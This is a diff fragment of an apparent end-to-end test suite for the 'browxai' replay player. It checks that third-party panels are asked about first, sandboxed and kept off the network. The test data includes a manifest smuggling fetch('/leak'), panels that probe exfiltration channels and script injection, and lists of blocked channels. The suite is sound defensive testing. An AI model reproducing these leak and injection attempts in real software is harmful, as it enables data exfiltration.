+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "asks before it runs a panel that is not part of browxai, and sends it nothing until then",
+    async () => {
+      const extra = await loadPanelDirectory(join(PANELS_DIR, "response-times"));
+      const url = await packPlayer(captured.artifactPath, "consent.html", [extra]);
+
+      const declined = await openPlayerPage(url);
+      try {
+        const dialog = declined.page.locator("dialog.panel-consent[open]");
+        await dialog.waitFor({ timeout: 30_000 });
+        const text = (await dialog.textContent()) ?? "";
+        expect(text).toContain('Run the panel "Responses"?');
+        expect(text).toContain("browxai");
+        expect(text).toContain("net/response");
+        expect(text).toContain("replay or higher");
+        expect(text).toContain("no network access");
+        expect(text).toContain("The recorded data is passed to it all the same");
+        // Cancel has the focus, and nothing exists for the panel yet.
+        expect(await declined.page.evaluate(() => document.activeElement?.className)).toBe(
+          "panel-consent-cancel",
+        );
+        expect(
+          await declined.page.locator('iframe[data-panel-frame="response-times"]').count(),
+        ).toBe(0);
+        expect(
+          await declined.page.locator('.panel-tab[data-panel-id="response-times"]').count(),
+        ).toBe(0);
+
+        await declined.page.click(".panel-consent-cancel");
+        await declined.page.waitForSelector(".banner-notice", { timeout: 10_000 });
+        expect(await declined.page.locator(".banner-notice").textContent()).toContain(
+          'The panel "Responses" was not run.',
+        );
+        expect(await declined.page.locator("#panel-tabs .panel-tab").count()).toBe(5);
+        expect(await declined.page.locator("iframe.panel-sandbox").count()).toBe(1);
+      } finally {
+        await declined.done();
+      }
+
+      const approved = await openPlayerPage(url);
+      try {
+        await approvePanels(approved.page, 1);
+        await approved.page.waitForSelector('.panel-tab[data-panel-id="response-times"]', {
+          timeout: 10_000,
+        });
+        await approved.page.click('.panel-tab[data-panel-id="response-times"]');
+        const rows = approved.page
+          .frameLocator('iframe[data-panel-frame="response-times"]')
+          .locator(".response-row");
+        await waitFor(async () => (await rows.count()) === 1, {
+          timeoutMs: 20_000,
+          what: "response-times rows after approval",
+        });
+      } finally {
+        await approved.done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "holds a panel that builds every network route from strings at run time",
+    async () => {
+      const url = await packPlayer(captured.artifactPath, "channels-panel.html", [channelsPanel()]);
+      const since = await quietMark();
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "channels");
+        for (const name of [
+          "fetch",
+          "xhr",
+          "image",
+          // No unsafe-eval: string code does not run.
+          "eval",
+          "function",
+          // The runtime takes these away before the panel script runs.
+          "beacon",
+          "webrtc",
+          "webrtcPrefixed",
+          "websocket",
+          "eventsource",
+          "worker",
+          "linkElement",
+          "iframeElement",
+        ]) {
+          expect(outcome[name], name).toBe("blocked");
+        }
+        expect(Object.values(outcome)).not.toContain("LOADED");
+        // Nothing arrived over HTTP, TCP or UDP. Only the HTTP counter is shown
+        // to move for this probe in a bare page in CI. For TCP and UDP the proof
+        // is the outcome above: the constructor and the element were refused.
+        await expectNoLeak(since);
+        // The rest of the player is unaffected by the failed panel.
+        expect(
+          await page.locator('.panel-tab[data-panel-id="network"]').getAttribute("data-count"),
+        ).not.toBeNull();
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  for (const [id, label] of NAVIGATION_FORMS) {
+    it(
+      `stops a panel that tries to move its frame by ${label}`,
+      async () => {
+        // The panel reports nothing, so the leak server is the only witness. A
+        // navigation that was allowed leaves within milliseconds, and a data: or
+        // blob: document that loaded would fetch from the server.
+        //
+        // The two location forms to an http host are a documented limit. The
+        // navigation is refused by frame-src, so no request, path or body reaches
+        // the host, but the browser opens a TCP connection to the host name
+        // first, which CI observed as one connection and no request. Those two
+        // assert what holds: no HTTP request and no other kind of event, and at
+        // most one connection for the one attempt. They record the connection and
+        // do not require it to be absent. Every other form must show nothing.
+        const url = await packPlayer(captured.artifactPath, `nav-${id}.html`, [
+          navigationPanel(id),
+        ]);
+        const since = await quietMark();
+        const { page, done } = await openPlayerPage(url);
+        try {
+          await approvePanels(page, 1);
+          await page.waitForSelector(`.panel-tab[data-panel-id="nav-${id}"]`, {
+            state: "attached",
+            timeout: 20_000,
+          });
+          if (HOST_NAME_LEAK_FORMS.has(id)) {
+            await leakedWithin(NAV_SETTLE_MS, since);
+            // A second connection for the same attempt would follow the first
+            // closely, so let the server go quiet before counting.
+            await quietMark(500);
+            const events = leak.log.slice(since);
+            expect(
+              describeLeaks(since).filter((_, i) => events[i]?.kind !== "http-connection"),
+              "events other than a connection on the leak server (a request, a TCP or UDP event)",
+            ).toEqual([]);
+            expect(
+              events.length,
+              `connections for one navigation attempt:\n${describeLeaks(since).join("\n")}`,
+            ).toBeLessThanOrEqual(1);
+            console.log(
+              `navigation form ${id}: ${events.length} connection(s) to the host, no request (documented limit)`,
+            );
+          } else {
+            await expectNoLeak(since, NAV_SETTLE_MS);
+          }
+          // The player page itself did not move.
+          expect(page.url()).toBe(url);
+          expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
+        } finally {
+          await done();
+        }
+      },
+      KEYSTONE_TIMEOUT,
+    );
+  }
+
+  it(
+    "gives a panel no nonce to copy onto a script it injects, and refuses the script",
+    async () => {
+      const url = await packPlayer(captured.artifactPath, "inject-panel.html", [injectPanel()]);
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "inject");
+        // With a nonce policy the first of these would be 'present' and the
+        // injection would run. Hash sources leave nothing to copy.
+        expect(outcome.nonceSeen).toBe("empty");
+        expect(outcome.withNonce).toBe("blocked");
+        expect(outcome.withoutNonce).toBe("blocked");
+        expect(outcome.dataUrl).toBe("blocked");
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "reports what a markup preconnect does, as a documented limit and not a guarantee",
+    async () => {
+      // Not an assertion that the hint is blocked. In Chromium the string sink
+      // throws under Trusted Types, so nothing is inserted. An engine that does
+      // not enforce them relies on the runtime's own sink guards, and on a link
+      // removed after insertion, which a browser that preconnects on insertion
+      // beats. The threat model lists this as a limit that the consent step
+      // covers. The case keeps the element guard asserted and records the rest.
+      const url = await packPlayer(captured.artifactPath, "preconnect-panel.html", [
+        preconnectPanel(),
+      ]);
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "preconnect");
+        expect(outcome.createElement).toBe("blocked");
+        expect(["blocked", "inserted"]).toContain(outcome.markup);
+        expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "refuses a blocked element however it is spelled, including inside a template or a shadow root",
+    async () => {
+      const url = await packPlayer(captured.artifactPath, "guards-panel.html", [guardsPanel()]);
+      const since = await quietMark();
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "guards");
+        for (const name of [
+          "plain",
+          "upper",
+          "options",
+          "prefixed",
+          "link",
+          "linkNS",
+          "object",
+          "embed",
+          "base",
+          "inTemplate",
+          "inShadow",
+          "inShadowViaNS",
+        ]) {
+          expect(outcome[name], name).toBe("blocked");
+        }
+        // Nothing else is in the way of an ordinary element.
+        expect(outcome.div).toBe("created");
+        // No frame was made, so no second realm exists to hold an unhardened
+        // RTCPeerConnection, and the one in this realm is gone.
+        expect(outcome.realms).toBe("0");
+        expect(outcome.rtc).toBe("blocked");
+        await expectNoLeak(since);
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "refuses a malformed manifest dropped on the player, and adds a good one as a tab",
+    async () => {
+      const good = await loadPanelDirectory(join(PANELS_DIR, "response-times"));
+      const badPath = join(workspace, "bad-panel.json");
+      const goodPath = join(workspace, "response-times.json");
+      await writeFile(
+        badPath,
+        JSON.stringify({ ...good, entry: { script: "fetch('/leak')" } }),
+        "utf8",
+      );
+      await writeFile(goodPath, JSON.stringify(good), "utf8");
+
+      const { page, done } = await openPlayerPage(playerUrl);
+      try {
+        const tabs = page.locator("#panel-tabs .panel-tab");
+        expect(await tabs.count()).toBe(5);
+
+        await page.setInputFiles("#file-picker", badPath);
+        await page.waitForSelector(".banner-notice", { timeout: 10_000 });
+        const notice = (await page.locator(".banner-notice").textContent()) ?? "";
+        expect(notice).toContain("bad-panel.json");
+        expect(notice).toContain("entry.script: calls fetch()");
+        expect(await tabs.count()).toBe(5);
+        // The replay stays open and usable.
+        expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
+
+        await page.setInputFiles("#file-picker", goodPath);
+        // It is not part of browxai, so the player asks before it adds the tab.
+        await approvePanels(page, 1);
+        await page.waitForSelector('.panel-tab[data-panel-id="response-times"]', {
+          timeout: 10_000,
+        });
+        expect(await tabs.count()).toBe(6);
+        expect(await page.locator(".banner-notice").count()).toBe(0);
+
+        await page.click('.panel-tab[data-panel-id="response-times"]');
+        const rows = page
+          .frameLocator('iframe[data-panel-frame="response-times"]')
+          .locator(".response-row");
+        await waitFor(async () => (await rows.count()) === 1, {
+          timeoutMs: 20_000,
+          what: "response-times rows",
+        });
+      } finally {
+        await done();
       }
     },
     KEYSTONE_TIMEOUT,
